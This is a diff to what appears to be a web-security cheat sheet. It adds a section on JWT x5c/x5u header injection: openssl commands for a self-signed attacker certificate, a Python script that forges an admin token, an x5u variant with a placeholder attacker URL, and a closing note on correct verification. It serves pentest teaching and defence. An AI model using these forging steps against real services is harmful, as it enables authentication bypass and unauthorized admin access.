@@ -21,6 +21,7 @@
 - [JWT Claims](#jwt-claims)
     - [JWT kid Claim Misuse](#jwt-kid-claim-misuse)
     - [JWKS - jku header injection](#jwks---jku-header-injection)
+    - [JWKS - x5c/x5u header injection](#jwks---x5cx5u-header-injection)
 - [Labs](#labs)
 - [References](#references)
 
@@ -504,6 +505,56 @@ You should create your own key pair for this attack and host it. It should look 
 [Signed with new Private key; Public key exported]
 ```
 
+### JWKS - x5c/x5u header injection
+
+The `x5c` header parameter embeds the X.509 certificate chain of the signing key directly in the token, as an array of base64-encoded (not base64url) DER certificates, the signing certificate first ([RFC 7515, Section 4.1.6](https://www.rfc-editor.org/rfc/rfc7515#section-4.1.6)). Its sibling `x5u` instead points to a URL hosting the certificate. If the server extracts the public key from the token-supplied certificate without validating the chain against a trusted CA or a pinned certificate, an attacker can embed a **self-signed** certificate, sign a forged token with the matching private key, and the signature will verify — the same self-referential trust flaw as `jwk` header injection, with X.509 material instead of a raw JWK.
+
+**Exploit**:
+
+- Generate a key pair and a self-signed certificate, then encode the certificate for the `x5c` header
+
+    ```ps1
+    openssl req -newkey rsa:2048 -nodes -keyout attacker.key -x509 -days 365 -out attacker.crt -subj "/CN=attacker"
+    openssl x509 -in attacker.crt -outform DER | base64 -w0
+    ```
+
+- Forge the token, embedding the certificate and signing with the private key
+
+    ```py
+    import base64
+
+    import jwt
+    from cryptography import x509
+    from cryptography.hazmat.primitives import serialization
+
+    with open("attacker.key", "rb") as f:
+        private_key = serialization.load_pem_private_key(f.read(), password=None)
+    with open("attacker.crt", "rb") as f:
+        cert = x509.load_pem_x509_certificate(f.read())
+
+    # x5c values are base64-encoded DER, not base64url (RFC 7515)
+    x5c = base64.b64encode(cert.public_bytes(serialization.Encoding.DER)).decode()
+
+    token = jwt.encode(
+        {"sub": "Administrator", "admin": True},
+        private_key,
+        algorithm="RS256",
+        headers={"x5c": [x5c]},
+    )
+    ```
+
+**Deconstructed**:
+
+```json
+{"typ":"JWT","alg":"RS256", "x5c":["MIIB[...]"]}.
+{"sub":"Administrator","admin":true}.
+[Signed with the private key matching the embedded self-signed certificate]
+```
+
+For `x5u`, host the certificate and point the header at it, e.g. `"x5u":"https://[ATTACKER.DOMAIN.TLD]/attacker.crt"`, signing the same way. Because the server fetches that URL, a vulnerable `x5u` handling is also an SSRF vector — test first with a callback URL to confirm the fetch happens.
+
+A correct verifier never resolves the verification key from `x5c`/`x5u` as-is: it pins a trusted key/certificate, or validates that the presented chain leads to a trusted CA and matches the expected subject.
+
 ## Labs
 
 - [PortSwigger - JWT authentication bypass via unverified signature](https://portswigger.net/web-security/jwt/lab-jwt-authentication-bypass-via-unverified-signature)
@@ -524,6 +575,7 @@ You should create your own key pair for this attack and host it. It should look 
 
 - [5 Easy Steps to Understanding JSON Web Token - Shaurya Sharma - December 21, 2019](https://web.archive.org/web/20210218162416/https://medium.com/cyberverse/five-easy-steps-to-understand-json-web-tokens-jwt-7665d2ddf4d5)
 - [Attacking JWT authentication - Sjoerd Langkemper - September 28, 2016](https://web.archive.org/web/20251102094325/https://www.sjoerdlangkemper.nl/2016/09/28/attacking-jwt-authentication/)
+- [Attacking JWT using X509 Certificates - Kurt Muhl - June 17, 2025](https://trustedsec.com/blog/attacking-jwt-using-x509-certificates)
 - [Club EH RM 05 - Intro to JSON Web Token Exploitation - Nishacid - February 23, 2023](https://web.archive.org/web/20250914204544/https://www.youtube.com/watch?v=d7wmUz57Nlg)
 - [Critical vulnerabilities in JSON Web Token libraries - Tim McLean - March 31, 2015](https://web.archive.org/web/20260207024257/https://auth0.com/blog/critical-vulnerabilities-in-json-web-token-libraries/)
 - [Hacking JSON Web Token (JWT) - pwnzzzz - May 3, 2018](https://web.archive.org/web/20180509012007/https://medium.com/101-writeups/hacking-json-web-token-jwt-233fe6c862e6)
